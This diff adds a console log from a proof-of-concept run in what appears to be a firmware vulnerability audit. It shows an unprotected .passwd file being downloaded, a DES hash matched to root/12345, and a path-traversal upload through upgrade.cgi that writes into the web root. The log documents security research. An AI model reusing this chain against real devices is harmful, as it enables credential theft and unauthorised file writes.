@@ -1,0 +1,16 @@
+$ python3 -I poc/poc_web.py http://127.0.0.1:40035 --user root --password 12345
+target http://127.0.0.1:40035
+GET /.passwd -> 200, 19 bytes, root:TfPLrFHU9Cqvo
+[+] step 1: Basic-auth user file downloaded without credentials (expected 200)
+[+] step 2: DES-crypt hash 'TfPLrFHU9Cqvo' matches root/12345
+POST /cgi-bin/upgrade.cgi (traversal filename, no credentials) -> 401 Basic realm=" "
+[+] step 3: without credentials Apache answers 401 (the CGI is behind Basic auth)
+POST /cgi-bin/upgrade.cgi (filename="../../../usr/local/apache/htdocs/poc_b04_18_6edd9f4a.html", root:**) -> 200
+[+] step 4: with credentials the upload is accepted (expected 200)
+GET /poc_b04_18_6edd9f4a.html (no credentials) -> 200, 23 bytes, 'B04-18-PoC-576d0ac3412f'
+[+] step 5: the traversed file is served from the DocumentRoot (expected 200)
+[+] step 5: body is the uploaded marker -> written outside /var/ftp/pub
+RESULT: all steps as expected
+/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/PBI/3800D__B04-18/poc/poc_web.py:67: DeprecationWarning: 'crypt' is deprecated and slated for removal in Python 3.13
+  import crypt
+[exit code 0]
